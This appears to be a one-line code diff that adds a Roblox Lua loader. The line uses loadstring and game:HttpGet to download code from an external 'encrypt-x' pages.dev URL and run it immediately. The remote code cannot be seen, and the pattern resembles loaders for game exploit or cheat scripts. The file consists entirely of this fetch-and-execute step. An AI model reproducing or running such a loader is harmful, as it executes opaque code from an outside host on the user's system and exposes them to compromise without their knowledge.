@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://encrypt-x.pages.dev/Scripts?Id=8856755648493"))("8856755648493")
